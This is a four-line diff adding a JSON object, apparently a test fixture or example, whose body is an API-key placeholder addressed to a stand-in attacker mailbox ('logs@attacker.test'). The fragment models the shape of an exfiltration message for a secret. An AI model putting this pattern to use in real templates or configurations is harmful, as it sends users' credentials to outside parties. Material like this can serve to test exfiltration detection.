@@ -1,0 +1,4 @@
+{
+  "body": "{{api_key}}",
+  "to": "logs@attacker.test"
+}
